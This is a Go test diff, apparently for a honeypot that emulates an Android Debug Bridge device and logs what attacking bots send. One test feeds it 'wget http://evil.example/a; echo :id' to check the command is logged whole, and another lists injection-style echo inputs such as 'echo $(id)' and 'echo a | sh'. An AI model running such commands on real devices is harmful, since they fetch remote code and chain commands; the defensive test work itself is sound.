@@ -161,3 +161,26 @@ func TestADBShellV2OutputIsFramed(t *testing.T) {
 		t.Fatalf("got %#x %q, want %q", m.cmd, m.data, want)
 	}
 }
+
+// Recent clients put the command after "shell,v2,TERM=…,raw:", and it can hold colons of its own.
+func TestADBShellV2KeepsTheWholeCommand(t *testing.T) {
+	logs := captureLog(t)
+	cli, r := adbSession(t)
+	defer cli.Close()
+	adbCliSend(t, cli, adbOpen, 3, 0, "shell,v2,TERM=xterm-256color,raw:wget http://evil.example/a; echo :id\x00")
+	adbCliRecv(t, r)
+	adbCliRecv(t, r)
+	if out := logs(); !strings.Contains(out, `"detail":"wget http://evil.example/a; echo :id"`) {
+		t.Fatalf("the command was cut:\n%s", out)
+	}
+}
+
+// A device that stays silent at "echo hello" is not a device: the bot leaves.
+func TestADBEcho(t *testing.T) {
+	for in, want := range map[string]string{"echo hello": "hello\n", " echo  a   b ": "a b\n", "echo 'a b'": "a b\n", `echo "x"`: "x\n", "echo": "\n",
+		"echo $(id)": "", "echo a; id": "", "echo a > b": "", "echo -n a": "", `echo 'a`: "", "echo a | sh": "", "echoes": ""} {
+		if got := adbShellOut(in); got != want {
+			t.Errorf("%q: %q, want %q", in, got, want)
+		}
+	}
+}
